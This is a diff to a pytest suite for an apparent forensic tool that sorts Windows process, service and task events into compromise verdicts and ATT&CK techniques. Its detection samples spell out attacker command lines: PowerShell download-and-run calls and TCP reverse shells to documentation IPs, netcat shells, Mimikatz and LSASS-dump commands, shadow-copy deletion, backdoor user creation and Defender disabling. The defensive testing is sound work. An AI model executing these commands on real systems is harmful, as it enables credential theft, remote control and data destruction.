@@ -102,15 +102,56 @@ def test_the_attackers_version_still_counts(ev, technique):
 
 
 PS1 = "powershell.exe "
+CHOCO = "iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))"
+
+
+@pytest.mark.parametrize("cmd", [
+    "-c \"Remove-Item C:\\Windows\\Temp\\* -Recurse\"", "-c \"Get-ChildItem C:\\Users\\Public\\Desktop\\\"",
+    "-ExecutionPolicy Bypass -File C:\\Windows\\Temp\\ansible-tmp\\setup.ps1", "-NoProfile -c \"" + CHOCO + "\"",
+    "-c \"$c = New-Object Net.Sockets.TcpClient('dc',389); $c.GetStream().Close()\"", ".\\deploy.ps1 -e prod", "-File D:\\powershell\\deploy.ps1 -e prod",
+    "docker run -e $env:TAG img", "-File C:\\ops\\deploy.ps1 -enc abcd", "-c \"Set-MpPreference -DisableRealtimeMonitoring $false\"",
+    "-c \"$ids=@('a1','b2','c3') -join ','; $a[1,2,3] -join ','; $p[-1..-3] -join '.'\""])
+def test_ordinary_powershell_never_makes_a_compromise(cmd):
+    ev = one(4688, PS1 + cmd, "powershell.exe")
+    r = build_reconstruction(ev)
+    assert r["malicious_basis"] == "" and r["verdict"] in ("quiet", "open"), r["summary"]
+    assert not ids(ev) & {"T1027", "T1140", "T1562.001"}
+
+
+@pytest.mark.parametrize("cmd", [
+    "-w hidden -c a", "-enc SQBFAFgA", "\"-enc\" SQBFAFgA", "-f C:/Users/Public/x.ps1", "-c \"iex (iwr http://203.0.113.5/a)\"", "Invoke-Mimikatz",
+    "-c \"Set-MpPreference -DisableRealtimeMonitoring $true\"", "-c \"iex $d; $c = New-Object Net.Sockets.TCPClient('203.0.113.5',443); $c.GetStream()\"",
+    "-c \"" + CHOCO + "; iex (iwr http://203.0.113.5/a)\""])
+def test_powershell_that_makes_one(cmd):
+    r = build_reconstruction(one(4688, PS1 + cmd, "powershell.exe"))
+    assert r["verdict"] == "confirmed", r["summary"]
+
+
+def test_ordinary_script_code_is_neither_injection_nor_obfuscation():
+    for text in ("[AppDomain]::CurrentDomain.GetAssemblies(); $xml = New-Object xml; $xml.Load($path)", "docker run -e $envName image",
+                 "$ids=@('a1','b2','c3') -join ','"):
+        assert not ids(one(4104, text)), text
+
+
+def test_dumping_credentials_has_its_technique():
+    ev = Evidence(host_name="S", processes=[{"pid": 1, "ppid": 0, "name": "m.exe", "path": "C:\\Windows\\Temp\\m.exe", "cmdline": "m.exe sekurlsa::logonpasswords", "created": "2026-05-02T10:00:00Z"}])
+    assert "T1003.001" in ids(ev) and "0-phase" not in build_reconstruction(ev)["summary"]
+    assert "T1003.001" in ids(one(4688, "rundll32.exe C:\\windows\\system32\\comsvcs.dll, MiniDump 612 C:\\o.dmp full", "rundll32.exe"))
+
+
 TELLING = {
     7045: ["%systemroot%\\RkQDlMzV.exe", "C:\\Windows\\RkQDlMzV.exe", SYS + "spool\\drivers\\color\\e.exe", PS1 + "-File C:\\ProgramData\\x.ps1",
            SYS + "wscript.exe C:\\ProgramData\\x.vbs", SYS + "mshta.exe C:\\ProgramData\\x.hta", SYS + "regsvr32 /s C:\\ProgramData\\x.dll",
-           SYS + "rundll32.exe \\\\192.0.2.4\\s\\x.dll,Run", "%ProgramData%\\a.exe", "C:\\PROGRA~3\\a.exe", "C:\\Windows\\Tasks\\a.exe", "%windir%\\Temp\\a.exe"],
+           SYS + "rundll32.exe \\\\192.0.2.4\\s\\x.dll,Run", "%ProgramData%\\a.exe", "C:\\PROGRA~3\\a.exe", "C:\\Windows\\Tasks\\a.exe", "%windir%\\Temp\\a.exe",
+           SYS + "net.exe user h P /add", "C:\\Windows\\Fonts\\x.exe", "C:\\nc.exe -e cmd.exe 192.0.2.4 443", "\\\\192.0.2.4@80\\dav\\x.exe"],
     4698: ["C:\\PerfLogs\\x.exe", "C:\\Windows\\Tasks\\x.exe", "C:\\Users\\bob\\AppData\\Roaming\\x.exe", "%APPDATA%\\x.exe", "%TEMP%\\x.exe", "%PUBLIC%\\x.exe",
-           "%ProgramData%\\x.exe", "\\\\192.0.2.4\\s\\x.exe", "wscript C:\\Users\\bob\\Documents\\x.vbs", "cmd /c start \"\" \"C:\\PROGRA~3\\x.exe\""],
+           "%ProgramData%\\x.exe", "\\\\192.0.2.4\\s\\x.exe", "wscript C:\\Users\\bob\\Documents\\x.vbs", "vssadmin delete shadows /all /quiet", "cmd /c net user h P@ss /add",
+           "powershell -c $env:comspec[4,24,25]-join''", "C:\\Windows\\RkQDlMzV.exe", "C:\\x.exe", "C:\\Intel\\x.exe", "\\\\192.0.2.4\\sysvol\\x.ps1",
+           "rundll32 C:/Users/Public/x.dll,a", "//192.0.2.4/s/x.exe", "cmd /c start \"\" \"C:\\PROGRA~3\\x.exe\""],
     "powershell.exe": [PS1 + x for x in (
         "-ep bypass -File C:\\Users\\Public\\x.ps1", "-f \\\\192.0.2.4\\s\\x.ps1", "-WindowStyle h -File a.ps1", "-w h -c a", "-wi hidden -c a", "-w 'hidden' -c a",
-        "-windowstyle:hidden -c a", "-w 1 -c a", "-enc %X%", "-enc $env:x", "/enc SQBFAFgA", "-ENCOD SQBFAFgA", "Invoke-Mimikatz",
+        "-windowstyle:hidden -c a", "-w 1 -c a", "-enc %X%", "-enc $env:x", "Stop-Service WinDefend", "net user h P@ss /add", "&('ie'+'x') $x", "-c \"& ([char[]](73,69,88) -join '')\"",
+        "-f //192.0.2.4/s/x.ps1", "/enc SQBFAFgA", "-ENCOD SQBFAFgA", "Invoke-Mimikatz",
         "irm http://203.0.113.5/a | iex", "$c = New-Object Net.Sockets.TCPClient('203.0.113.5',443); $s = $c.GetStream()",
         "Set-MpPreference -DisableRealtimeMonitoring $true", "-c \"& { $env:TEMP\\a.ps1 }\"")],
     "rundll32.exe": ["rundll32 \\\\host\\s\\x.dll,Run", "rundll32 C:\\PerfLogs\\x.dll,Run", "rundll32 C:\\windows\\system32\\comsvcs.dll, MiniDump 612 C:\\o.dmp full",
@@ -118,7 +159,8 @@ TELLING = {
 }
 ORDINARY = {
     7045: [SYS + "svchost.exe -k netsvcs -p", "\\SystemRoot\\System32\\drivers\\a.sys", "%ProgramFiles%\\V\\a.exe", "%windir%\\system32\\a.exe", "C:\\PROGRA~1\\V\\a.exe",
-           "\"C:\\Program Files (x86)\\V\\a.exe\" -k", "C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18\\MsMpEng.exe", ""],
+           "\"C:\\Program Files (x86)\\V\\a.exe\" -k", "\"C:\\Program Files\\Mon\\agent.exe\" --url https://mon.example/x",
+           "C:\\Program Files\\Java\\bin\\..\\jre\\java.exe", "C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18\\MsMpEng.exe", ""],
     4698: ["D:\\jobs\\nightly.cmd", SYS + "defrag.exe C: -h", "\\\\corp.example\\NETLOGON\\logon.cmd", ""],
     "powershell.exe": [PS1 + "-ExecutionPolicy Bypass -File C:\\ops\\a.ps1 -e prod", PS1 + "Get-Service", PS1 + "-File \\\\dc1\\SYSVOL\\corp\\a.ps1", ""],
     "rundll32.exe": ["rundll32.exe shell32.dll,Control_RunDLL", "rundll32.exe C:\\Windows\\system32\\davclnt.dll,DavSetCookie", ""],
@@ -199,7 +241,8 @@ def test_a_large_packed_blob_is_seen_whatever_letters_it_holds():
 
 
 @pytest.mark.parametrize("text", ["{0}" * 11000, "73," * 11000, "'a'," * 8000, "[char]" * 5000, "-split " * 4500, "\\\\" * 16000, "-e " * 10000, "powershell " * 3000,
-                                  "virtualalloc " * 2500, "$a[" * 10000, "-join" * 6000, "%a" * 15000, "http" * 8000, "minidump " * 3500])
+                                  "virtualalloc " * 2500, "$a[" * 10000, "-join" * 6000, "%a" * 15000, "http" * 8000, "minidump " * 3500, "certutil https" * 2300, "certutil " * 3500, "c:/a" * 8000, "\\a\\.." * 6000, "net user " * 3500,
+                                  "$a = [appdomain]::currentdomain " * 1000, "set-mppreference " * 1900, "& ('a'" * 5000])
 def test_no_text_an_attacker_writes_can_stall_the_rules(text):
     import time
     start = time.perf_counter()
@@ -247,6 +290,38 @@ class TestAProgramInATemporaryFolder:
         ev.processes[0]["cmdline"] = self.TEMP + "update.exe sekurlsa::logonpasswords exit"
         assert build_reconstruction(ev)["malicious_basis"] == "evidence"
 
+    def test_the_same_name_in_another_folder_does_not_tie_it(self):
+        ev = self.host(name="OneDriveSetup.exe")
+        ev.registry = [{"hive": "HKU", "key": "Run", "value_name": "OneDriveSetup", "category": "run", "last_write": "", "value_data": "C:\\Windows\\SysWOW64\\OneDriveSetup.exe /thfirstsetup"}]
+        ev.processes[0]["cmdline"] = self.TEMP + "OneDriveSetup.exe /log C:\\Windows\\Temp\\setup.log"
+        assert build_reconstruction(ev)["malicious_basis"] == "location"
+
+    def test_with_three_techniques_beside_it_the_host_is_likely_and_every_text_agrees(self):
+        ev = self.host(events=[event(1102, detail="The audit log was cleared"), event(4720, detail="A user account was created: x"),
+                               event(4688, "vssadmin delete shadows /all /quiet", "vssadmin.exe")])
+        r, b = build_reconstruction(ev), build_brief(ev)
+        assert r["verdict"] == "likely" and r["summary"].startswith("Likely compromise") and "ties this program to an attack" in r["root_cause"]
+        assert "until shown otherwise" in b["assessment"]
+
+    def test_a_case_of_such_hosts_says_so_and_leads_nobody_astray(self, tmp_path):
+        import hashlib
+        import json
+
+        from afa.correlate import open_case
+        for h in ("A", "B"):
+            d = tmp_path / h
+            d.mkdir()
+            ev = self.host()
+            files = {"processes.json": ev.processes, "network.json": ev.network}
+            for n, rows in files.items():
+                (d / n).write_text(json.dumps(rows))
+            (d / "manifest.json").write_text(json.dumps({"case_id": "C", "host": {"computer": h}, "files": [
+                {"name": n, "sha256": hashlib.sha256((d / n).read_bytes()).hexdigest().upper()} for n in files]}))
+        c = open_case(tmp_path).campaign
+        assert c["confidence"] == "low" and "on none of them does anything confirm" in c["root_cause"]
+        assert any(n.startswith("On A, B the only sign") for n in c["notes"])
+        assert {r["place"] for r in c["host_ranking"]["items"]} == {"leads"}
+
     def test_another_files_name_does_not_tie_it(self):
         ev = self.host(name="setup.exe", events=[event(7045, "D:\\apps\\vendorsetup.exe", service_name="v")])
         assert build_reconstruction(ev)["malicious_basis"] == "location"
@@ -263,5 +338,5 @@ def test_many_techniques_without_a_first_program_are_not_called_quiet():
         event(7045, "C:\\Users\\Public\\a.exe", service_name="a"), event(4720, detail="A user account was created: x"),
         event(4688, "vssadmin delete shadows /all /quiet", "vssadmin.exe"), event(1102, detail="The audit log was cleared")])
     r, b = build_reconstruction(ev), build_brief(ev)
-    assert "No first malicious program was found" in r["summary"] and "T1490" in r["summary"]
-    assert b["severity"] == "Critical" and "how it began is open" in b["assessment"]
+    assert r["verdict"] == "likely" and "how it began is open" in r["summary"] and "T1490" in r["summary"]
+    assert b["severity"] == "Critical" and "how it began is open" in b["assessment"] and "confirmed" not in b["assessment"]
